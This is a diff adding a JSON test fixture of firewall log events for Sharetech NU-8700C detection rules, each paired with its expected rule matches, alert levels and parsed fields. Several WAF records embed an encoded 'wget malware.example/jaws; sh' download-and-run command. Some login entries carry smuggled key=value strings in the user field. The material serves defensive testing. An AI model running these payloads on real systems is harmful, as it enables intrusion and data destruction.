@@ -1,0 +1,580 @@
+[
+ {
+  "event": "Sep 12 10:49:27 fw1 conntrack: CEF:0|Sharetech|NU-8700C|9.0.3|10|TRAFFIC|10|deviceExternalId=P00000001 dvchost=NU-8700C cs1Label=Rule cs1=15c act=allow proto=TCP start=1757645301000 end=1757645367000 src=10.0.6.67 dst=10.0.0.80 spt=50237 dpt=13111 out=1503 in=1394 cn1Label=APP cn1=0",
+  "location": "192.0.2.1",
+  "rules": [],
+  "from4x": "none (L0)",
+  "note": "real traffic record: never alerted (rule 100501 level 0) [5.x: traffic records are discard_event() in this space]",
+  "fields": {
+   "event.dataset": "sharetech.traffic"
+  }
+ },
+ {
+  "event": "Sep 12 12:00:05 fw1 conntrack: CEF:0|Sharetech|NU-8700C|9.0.3|10|TRAFFIC|10| deviceExternalId=P00000001 dvchost=NU-8700C cs1Label=Rule cs1=129 act=allow proto=TCP start=1757649325000 end=1757649605000 src=10.0.6.153 dst=203.0.113.54 spt=56024 dpt=443 out=2110 in=13420 cn1Label=APP cn1=1270",
+  "location": "192.0.2.1",
+  "rules": [],
+  "from4x": "none (L0)",
+  "note": "traffic record with a space after the header (as pasted into logtest in the site notes) [5.x: traffic records are discard_event() in this space]",
+  "fields": {
+   "event.dataset": "sharetech.traffic"
+  }
+ },
+ {
+  "event": "Oct  8 15:33:38 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=fwadmin src=10.0.0.113 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Success",
+  "location": "192.0.2.1",
+  "rules": [
+   "100571"
+  ],
+  "from4x": "100571 L3",
+  "note": "real successful admin login from the LAN: level 3",
+  "fields": {
+   "user.name": "fwadmin",
+   "source.ip": "10.0.0.113",
+   "event.outcome": "success",
+   "event.dataset": "sharetech.login",
+   "observer.product": "NU-8700C",
+   "observer.version": "9.0.3",
+   "event.provider": "SYSTEM_EVENT_LOGIN",
+   "event.action": "Login",
+   "event.reason": "System Login",
+   "tags": "sharetech.internal-source"
+  }
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=fwadmin src=198.51.100.20 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Success",
+  "location": "192.0.2.1",
+  "rules": [
+   "100580"
+  ],
+  "from4x": "100580 L8",
+  "note": "admin login from a public address: the management interface is reachable from outside"
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=111 src=10.0.0.113 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Fail",
+  "location": "192.0.2.1",
+  "rules": [
+   "100572"
+  ],
+  "from4x": "100572 L5",
+  "note": "real failed admin login (typed account 111)",
+  "fields": {
+   "user.name": "111",
+   "event.outcome": "failure"
+  }
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=fwadmin src=198.51.100.21 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Fail",
+  "location": "192.0.2.1",
+  "rules": [
+   "100572"
+  ],
+  "from4x": "100573 L10",
+  "note": "fifth failure from one address: brute force [5.x: the per-event finding is 100572; 4.x 100573 is monitor 100573; 4.x had 4 earlier lines]"
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=fwadmin src=198.51.100.22 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Success",
+  "location": "192.0.2.1",
+  "rules": [
+   "100580"
+  ],
+  "from4x": "100581 L12",
+  "note": "success right after a brute force from the same address [5.x: the per-event finding is 100580; 4.x 100581 is monitor 100581; 4.x had 5 earlier lines]"
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=fwadmin src=198.51.100.23 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Success",
+  "location": "192.0.2.1",
+  "rules": [
+   "100580"
+  ],
+  "from4x": "100580 L8",
+  "note": "four failures then success: below the brute-force count, so the success is only a public login [4.x had 4 earlier lines]"
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=x outcome=Success src=198.51.100.24 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Fail",
+  "location": "192.0.2.1",
+  "rules": [
+   "100505"
+  ],
+  "from4x": "100505 L10",
+  "note": "account typed as \"x outcome=Success\": the failure would read as a success; flagged, no login marker",
+  "fields": {
+   "user.name": "x",
+   "error.message": "outcome= appears twice",
+   "tags": "sharetech.duplicate-key"
+  }
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[9455]: CEF:0|Sharetech|NU-8700C|9.0.3|1001|SYSTEM_EVENT_LOGIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759908837000 suser=x src=10.0.0.5 src=198.51.100.25 SharetechManagementIP=10.0.0.1 act=Login cs1Label=Path cs1=System Login cs2Label=Function cs2=System Login outcome=Fail",
+  "location": "192.0.2.1",
+  "rules": [
+   "100505"
+  ],
+  "from4x": "100505 L10",
+  "note": "account typed as \"x src=10.0.0.5\": the source would be forged to an internal address",
+  "fields": {
+   "error.message": "src= appears twice"
+  }
+ },
+ {
+  "event": "Oct  8 14:37:01 fw1 vpnlog: CEF:0|Sharetech|NU-8700C|9.0.3|112|VPN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759905397000 cs1Label=VpnType cs1=SSLVPN suser=x src=10.0.0.5 src=198.51.100.26 cs2Label=Event cs2=REFUSE",
+  "location": "192.0.2.1",
+  "rules": [
+   "100505"
+  ],
+  "from4x": "100505 L10",
+  "note": "the same through the VPN login"
+ },
+ {
+  "event": "Oct  8 14:37:01 fw1 vpnlog: CEF:0|Sharetech|NU-8700C|9.0.3|112|VPN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759905397000 cs1Label=VpnType cs1=SSLVPN suser=alice src=198.51.100.30 cs2Label=Event cs2=Login",
+  "location": "192.0.2.1",
+  "rules": [
+   "100576"
+  ],
+  "from4x": "100576 L3",
+  "note": "real SSL VPN login (event spelled \"Login\")",
+  "fields": {
+   "user.name": "alice",
+   "service.name": "SSLVPN",
+   "event.action": "Login",
+   "event.outcome": "success",
+   "source.ip": "198.51.100.30"
+  }
+ },
+ {
+  "event": "Oct  8 15:45:02 fw1 vpnlog: CEF:0|Sharetech|NU-8700C|9.0.3|112|VPN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759905397000 cs1Label=VpnType cs1=SSLVPN suser=alice src=198.51.100.30 cs2Label=Event cs2=Logout",
+  "location": "192.0.2.1",
+  "rules": [],
+  "from4x": "none (L0)",
+  "note": "real VPN logout: silent"
+ },
+ {
+  "event": "Oct  8 16:42:01 fw1 vpnlog: CEF:0|Sharetech|NU-8700C|9.0.3|112|VPN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759905397000 cs1Label=VpnType cs1=SSLVPN suser=bob src=198.51.100.31 cs2Label=Event cs2=REFUSE",
+  "location": "192.0.2.1",
+  "rules": [
+   "100577"
+  ],
+  "from4x": "100577 L5",
+  "note": "real refused VPN login",
+  "fields": {
+   "event.outcome": "failure",
+   "tags": "sharetech.vpn-refused"
+  }
+ },
+ {
+  "event": "Oct  8 14:37:01 fw1 vpnlog: CEF:0|Sharetech|NU-8700C|9.0.3|112|VPN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759905397000 cs1Label=VpnType cs1=SSLVPN suser=carol src=198.51.100.32 cs2Label=Event cs2=REFUSE",
+  "location": "192.0.2.1",
+  "rules": [
+   "100577"
+  ],
+  "from4x": "100578 L10",
+  "note": "fifth refusal from one address [5.x: the per-event finding is 100577; 4.x 100578 is monitor 100578; 4.x had 4 earlier lines]"
+ },
+ {
+  "event": "Oct  8 14:37:01 fw1 vpnlog: CEF:0|Sharetech|NU-8700C|9.0.3|112|VPN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759905397000 cs1Label=VpnType cs1=SSLVPN suser=dave src=198.51.100.33 cs2Label=Event cs2=Login",
+  "location": "192.0.2.1",
+  "rules": [
+   "100576"
+  ],
+  "from4x": "100582 L12",
+  "note": "VPN login right after a run of refusals from it [5.x: the per-event finding is 100576; 4.x 100582 is monitor 100582; 4.x had 5 earlier lines]"
+ },
+ {
+  "event": "Oct  8 14:37:01 fw1 vpnlog: CEF:0|Sharetech|NU-8700C|9.0.3|112|VPN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759905397000 cs1Label=VpnType cs1=SSLVPN suser=erin src=198.51.100.49 cs2Label=Event cs2=REFUSE",
+  "location": "192.0.2.1",
+  "rules": [
+   "100577"
+  ],
+  "from4x": "100584 L10",
+  "note": "one account refused from eight different addresses: distributed guessing [5.x: the per-event finding is 100577; 4.x 100584 is monitor 100584; 4.x had 7 earlier lines]"
+ },
+ {
+  "event": "Oct  8 11:24:01 fw1 FirewallDefense: CEF:0|Sharetech|NU-8700C|9.0.3|50|FIREWALL_PROTECT|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759893833000 cs1Label=AttackType cs1=SANDSTORM_IP deviceInboundInterface=zone2 src=203.0.113.14 dst=198.51.100.10 proto=TCP dpt=2222 cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100510"
+  ],
+  "from4x": "100510 L6",
+  "note": "real Sandstorm reputation block from the Internet: background noise, level 6",
+  "fields": {
+   "rule.category": "SANDSTORM_IP",
+   "source.ip": "203.0.113.14",
+   "destination.ip": "198.51.100.10",
+   "destination.port": 2222,
+   "network.transport": "tcp",
+   "observer.ingress.zone": "zone2",
+   "event.dataset": "sharetech.protect",
+   "process.name": "FirewallDefense"
+  }
+ },
+ {
+  "event": "Oct  8 11:24:01 fw1 FirewallDefense: CEF:0|Sharetech|NU-8700C|9.0.3|50|FIREWALL_PROTECT|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759893833000 cs1Label=AttackType cs1=SANDSTORM_IP deviceInboundInterface=zone2 src=10.0.3.40 dst=203.0.113.99 proto=TCP dpt=443 cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100512"
+  ],
+  "from4x": "100512 L10",
+  "note": "an internal host trying to reach a reputation-listed address: a lead"
+ },
+ {
+  "event": "Oct  8 11:24:01 fw1 FirewallDefense: CEF:0|Sharetech|NU-8700C|9.0.3|50|FIREWALL_PROTECT|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759893833000 cs1Label=AttackType cs1=SANDSTORM_IP deviceInboundInterface=zone2 src=203.0.113.15 dst=198.51.100.10 proto=TCP dpt=22 cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100510"
+  ],
+  "from4x": "100590 L10",
+  "note": "20 blocks from one source in a minute [5.x: the per-event finding is 100510; 4.x 100590 is monitor 100590; 4.x had 19 earlier lines]"
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=SCAN cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3= msg=ET_SCAN_MS_Terminal_Server_Traffic_on_Non-standard_Port act=Log proto=TCP src=203.0.113.92 dst=10.0.0.5 spt=65176 dpt=25 cat=2023753",
+  "location": "192.0.2.1",
+  "rules": [
+   "100520"
+  ],
+  "from4x": "100520 L6",
+  "note": "real inbound scan signature: level 6 (EventLevel 20 is on everything)",
+  "fields": {
+   "rule.category": "SCAN",
+   "rule.name": "ET_SCAN_MS_Terminal_Server_Traffic_on_Non-standard_Port",
+   "rule.id": "2023753",
+   "event.severity": 20,
+   "source.port": 65176,
+   "vulnerability.id": null
+  }
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=POLICY cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3= msg=ET_POLICY_Self_Signed_SSL_Certificate_(SomeOrganizationalUnit) act=Log proto=TCP src=10.0.1.150 dst=203.0.113.130 spt=443 dpt=44129 cat=2013659",
+  "location": "192.0.2.1",
+  "rules": [
+   "100525"
+  ],
+  "from4x": "100525 L3",
+  "note": "real policy notice from an internal server (its own self-signed certificate): level 3, not \"internal attacker\""
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=WEB_SERVER cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3= msg=GPL_WEB_SERVER_403_Forbidden act=Log proto=TCP src=203.0.113.166 dst=10.0.4.177 spt=80 dpt=53936 cat=2101201",
+  "location": "192.0.2.1",
+  "rules": [],
+  "from4x": "none (L0)",
+  "note": "real 403 response signature: an error response, excluded",
+  "fields": {
+   "tags": "sharetech.ips-error-response"
+  }
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=WEB_SERVER cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3= msg=GPL_WEB_SERVER_403_Forbidden act=Log proto=TCP src=10.0.0.4 dst=203.0.113.170 spt=443 dpt=50111 cat=2101201",
+  "location": "192.0.2.1",
+  "rules": [],
+  "from4x": "none (L0)",
+  "note": "the same from an internal web server answering a scanner: still excluded, not level 10"
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=SCAN cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3= msg=ET_SCAN_Nmap_Scripting_Engine_User-Agent_Detected_(Nmap_Scripting_Engine) act=Log proto=TCP src=10.0.0.66 dst=10.0.0.9 spt=51515 dpt=80 cat=2009358",
+  "location": "192.0.2.1",
+  "rules": [
+   "100527"
+  ],
+  "from4x": "100527 L10",
+  "note": "an internal host scanning: level 10"
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=WEB_SPECIFIC_APPS cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3=CVE-2017-5638 msg=ET_EXPLOIT_Apache_Struts_RCE act=Log proto=TCP src=203.0.113.93 dst=10.0.0.4 spt=40000 dpt=443 cat=2024043",
+  "location": "192.0.2.1",
+  "rules": [
+   "100524"
+  ],
+  "from4x": "100524 L8",
+  "note": "inbound exploit attempt with a CVE",
+  "fields": {
+   "vulnerability.id": "CVE-2017-5638",
+   "tags": "sharetech.ips-cve"
+  }
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=TROJAN cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3= msg=ET_TROJAN_Cobalt_Strike_Beacon_Observed act=Drop proto=TCP src=10.0.3.41 dst=203.0.113.200 spt=50123 dpt=443 cat=2027082",
+  "location": "192.0.2.1",
+  "rules": [
+   "100528"
+  ],
+  "from4x": "100528 L12",
+  "note": "trojan signature (blocked or not): possible compromise, level 12",
+  "fields": {
+   "tags": "sharetech.ips-compromise",
+   "event.action": "Drop"
+  }
+ },
+ {
+  "event": "Oct  8 16:59:02 fw1 ipssyslog: CEF:0|Sharetech|NU-8700C|9.0.3|20|IPS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759913906000 cs1Label=ClassName cs1=SCAN cs2Label=EventLevel cs2=20 cs3Label=CveEvent cs3= msg=ET_SCAN_Suspicious_inbound_to_mySQL_port_3306 act=Log proto=TCP src=203.0.113.94 dst=10.0.0.5 spt=40001 dpt=3306 cat=2010937",
+  "location": "192.0.2.1",
+  "rules": [
+   "100520"
+  ],
+  "from4x": "100591 L10",
+  "note": "10 IPS events from one source in a minute [5.x: the per-event finding is 100520; 4.x 100591 is monitor 100591; 4.x had 9 earlier lines]"
+ },
+ {
+  "event": "Oct  8 16:44:02 fw1 waflog: CEF:0|Sharetech|NU-8700C|9.0.3|120|WAF_RECORD|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759912992000 cs3Label=Hostname cs3=203.0.113.215 cs4Label=DstServer cs4=10.0.0.4:888 cs5Label=Url cs5=https://mail.example.com:888%2FWebMailAPI%2FgetMailList%3Fkey%3Dabc%26folder%3DUNREAD%26search%3D%7B%250A%2B%2B%2522all%2522%257D cs6Label=Event cs6=[942110] Restricted SQL Character Anomaly Detection (args): # of special characters exceeded (12) SharetechAction=Log cat=SQL Injection Attack cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100531"
+  ],
+  "from4x": "100531 L7",
+  "note": "real WAF SQL injection record; client address from cs3",
+  "fields": {
+   "source.ip": "203.0.113.215",
+   "source.address": "203.0.113.215",
+   "destination.address": "10.0.0.4:888",
+   "destination.ip": "10.0.0.4",
+   "destination.port": 888,
+   "rule.id": "942110",
+   "rule.description": "Restricted SQL Character Anomaly Detection (args): # of special characters exceeded (12)",
+   "rule.category": "SQL Injection Attack",
+   "event.action": "Log",
+   "tags": "sharetech.waf-sqli"
+  }
+ },
+ {
+  "event": "Oct  8 16:44:02 fw1 waflog: CEF:0|Sharetech|NU-8700C|9.0.3|120|WAF_RECORD|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759912992000 cs3Label=Hostname cs3=203.0.113.217 cs4Label=DstServer cs4=10.0.1.150:80 cs5Label=Url cs5=http://127.0.0.1:80%2Fshell%3Fcd%2B%2Ftmp%3Brm%2B-rf%2B%2A%3Bwget%2B+malware.example%2Fjaws%3Bsh%2B%2Ftmp%2Fjaws cs6Label=Event cs6=[902350] Remote Command Execution: Unix Command Injection #2 SharetechAction=Log cat=Remote Command Execution cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100547"
+  ],
+  "from4x": "100547 L10",
+  "note": "real RCE attempt that the WAF only logged: it reached the server, level 10",
+  "fields": {
+   "tags": "sharetech.waf-logged",
+   "rule.category": "Remote Command Execution"
+  }
+ },
+ {
+  "event": "Oct  8 16:44:02 fw1 waflog: CEF:0|Sharetech|NU-8700C|9.0.3|120|WAF_RECORD|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759912992000 cs3Label=Hostname cs3=203.0.113.218 cs4Label=DstServer cs4=10.0.1.150:80 cs5Label=Url cs5=http://127.0.0.1:80%2Fshell%3Fcd%2B%2Ftmp%3Brm%2B-rf%2B%2A%3Bwget%2B+malware.example%2Fjaws%3Bsh%2B%2Ftmp%2Fjaws cs6Label=Event cs6=[902350] Remote Command Execution: Unix Command Injection #2 SharetechAction=Block cat=Remote Command Execution cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100534"
+  ],
+  "from4x": "100534 L8",
+  "note": "the same when blocked: level 8",
+  "fields": {
+   "tags": "sharetech.waf-rce",
+   "event.action": "Block"
+  }
+ },
+ {
+  "event": "Oct  8 16:44:02 fw1 waflog: CEF:0|Sharetech|NU-8700C|9.0.3|120|WAF_RECORD|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759912992000 cs3Label=Hostname cs3=203.0.113.156 cs4Label=DstServer cs4=10.0.0.4:443 cs5Label=Url cs5=https://198.51.100.11%2F.git%2Fconfig cs6Label=Event cs6=[930130] Host header is a numeric IP address SharetechAction=Log cat=Numeric IP Address cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100537"
+  ],
+  "from4x": "100537 L4",
+  "note": "real numeric-host record (scanner hitting the IP): level 4"
+ },
+ {
+  "event": "Oct  8 16:44:02 fw1 waflog: CEF:0|Sharetech|NU-8700C|9.0.3|120|WAF_RECORD|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759912992000 cs3Label=Hostname cs3=203.0.113.156 cs4Label=DstServer cs4=10.0.0.4:443 cs5Label=Url cs5=https://198.51.100.11%2F.git%2Fconfig cs6Label=Event cs6=[930130] Restricted File Access Attempt SharetechAction=Log cat=Local File Inclusion Attack cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100535"
+  ],
+  "from4x": "100535 L7",
+  "note": "real restricted-file record (.git/config probe)"
+ },
+ {
+  "event": "Oct  8 16:44:02 fw1 waflog: CEF:0|Sharetech|NU-8700C|9.0.3|120|WAF_RECORD|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759912992000 cs3Label=Hostname cs3=203.0.113.219 cs4Label=DstServer cs4=10.0.1.150:80 cs5Label=Url cs5=http://127.0.0.1:80%2Fshell%3Fcd%2B%2Ftmp%3Brm%2B-rf%2B%2A%3Bwget%2B+malware.example%2Fjaws%3Bsh%2B%2Ftmp%2Fjaws cs6Label=Event cs6=[902350] Remote Command Execution: Unix Command Injection #2 SharetechAction=Log cat=Remote Command Execution cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100547"
+  ],
+  "from4x": "100594 L12",
+  "note": "five command execution attempts from one source [5.x: the per-event finding is 100547; 4.x 100594 is monitor 100594; 4.x had 4 earlier lines]"
+ },
+ {
+  "event": "Oct  8 16:44:02 fw1 waflog: CEF:0|Sharetech|NU-8700C|9.0.3|120|WAF_RECORD|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759912992000 cs3Label=Hostname cs3=203.0.113.220 cs4Label=DstServer cs4=10.0.0.4:443 cs5Label=Url cs5=https://198.51.100.11%2Findex.php%3Fq%3D1%27 cs6Label=Event cs6=[942100] SQL Injection Attack Detected via libinjection SharetechAction=Log cat=SQL Injection Attack cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100531"
+  ],
+  "from4x": "100595 L10",
+  "note": "ten WAF events from one source in five minutes [5.x: the per-event finding is 100531; 4.x 100595 is monitor 100595; 4.x had 9 earlier lines]"
+ },
+ {
+  "event": "Oct  8 16:44:02 fw1 waflog: CEF:0|Sharetech|NU-8700C|9.0.3|120|WAF_RECORD|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759912992000 cs3Label=Hostname cs3=203.0.113.221 cs4Label=DstServer cs4=10.0.0.4:443 cs5Label=Url cs5=https://198.51.100.11%2Fx cs6Label=Event cs6=[942100] x SharetechAction=Log cat=SQL Injection Attack cat=Numeric IP Address cnt=1",
+  "location": "192.0.2.1",
+  "rules": [
+   "100505"
+  ],
+  "from4x": "100505 L10",
+  "note": "a WAF value carrying a second cat=: flagged as possible injection",
+  "fields": {
+   "error.message": "cat= appears twice",
+   "rule.category": "SQL Injection Attack"
+  }
+ },
+ {
+  "event": "Oct  8 14:12:01 fw1 anomalylog: CEF:0|Sharetech|NU-8700C|9.0.3|90|ADVANCE_PROTECT|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759903891000 src=10.0.5.33 act=Notify msg= reason=Session cs1Label=LimitValue cs1=200 cs2Label=ActualValue cs2=218 cs3Label=Period cs3=120",
+  "location": "192.0.2.1",
+  "rules": [
+   "100541"
+  ],
+  "from4x": "100541 L6",
+  "note": "real session-limit record",
+  "fields": {
+   "event.reason": "Session: 218 over 200 in 120 s",
+   "source.ip": "10.0.5.33",
+   "event.action": "Notify",
+   "tags": "sharetech.anomaly-session"
+  }
+ },
+ {
+  "event": "Oct  8 14:06:01 fw1 appsyslog: CEF:0|Sharetech|NU-8700C|9.0.3|40|APPLICATION_CONTROLL|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759903538000 cs1Label=AppName cs1= cs2Label=AppGroup cs2=Unknown act=DROP proto=TCP src=10.0.3.200 dst=203.0.113.202 spt=58129 dpt=443",
+  "location": "192.0.2.1",
+  "rules": [
+   "100551"
+  ],
+  "from4x": "100551 L3",
+  "note": "real application-control drop (empty AppName): level 3",
+  "fields": {
+   "rule.category": "Unknown",
+   "network.application": null,
+   "event.action": "DROP",
+   "tags": "sharetech.app-dropped"
+  }
+ },
+ {
+  "event": "Oct  8 11:26:15 fw1 syslog_sys[26298]: CEF:0|Sharetech|NU-8700C|9.0.3|1401|SYSTEM_EVENT_IPADDRESS|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759893975000 suser=fwadmin src=10.0.0.51 SharetechManagementIP=10.0.0.1 act=Edit cs1Label=Path cs1=Object > IP Address > IP Address Group cs2Label=Function cs2=IP Address Group cs3Label=Name cs3=SERVER cs4Label=SelectMembers cs4=Server-AD01   HostA_ESXI-112     IDRAC-91        FILE-2025 SharetechUserDefine=10.0.0.10     10.0.0.102   10.0.0.103",
+  "location": "192.0.2.1",
+  "rules": [
+   "100561"
+  ],
+  "from4x": "100561 L5",
+  "note": "real address-group edit (values with spaces and tabs)",
+  "fields": {
+   "event.reason": "Object > IP Address > IP Address Group",
+   "service.target.type": "IP Address Group",
+   "service.target.name": "SERVER",
+   "event.action": "Edit",
+   "event.dataset": "sharetech.config"
+  }
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[26298]: CEF:0|Sharetech|NU-8700C|9.0.3|1402|SYSTEM_EVENT_POLICY|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759893975000 suser=fwadmin src=10.0.0.51 SharetechManagementIP=10.0.0.1 act=Edit cs1Label=Path cs1=Policy > Outgoing cs2Label=Function cs2=Outgoing cs3Label=Name cs3=Allow-All",
+  "location": "192.0.2.1",
+  "rules": [
+   "100562"
+  ],
+  "from4x": "100562 L7",
+  "note": "security policy edit"
+ },
+ {
+  "event": "Oct  8 15:33:57 fw1 syslog_sys[26298]: CEF:0|Sharetech|NU-8700C|9.0.3|1403|SYSTEM_EVENT_ADMIN|10|deviceExternalId=P00000001 dvchost=NU-8700C deviceCustomDate1Label=EventTime deviceCustomDate1=1759893975000 suser=fwadmin src=10.0.0.51 SharetechManagementIP=10.0.0.1 act=Add cs1Label=Path cs1=System > Administrator cs2Label=Function cs2=Administrator cs3Label=Name cs3=backup2",
+  "location": "192.0.2.1",
+  "rules": [
+   "100563"
+  ],
+  "from4x": "100563 L9",
+  "note": "administrator account added",
+  "fields": {
+   "user.target.name": "backup2"
+  }
+ },
+ {
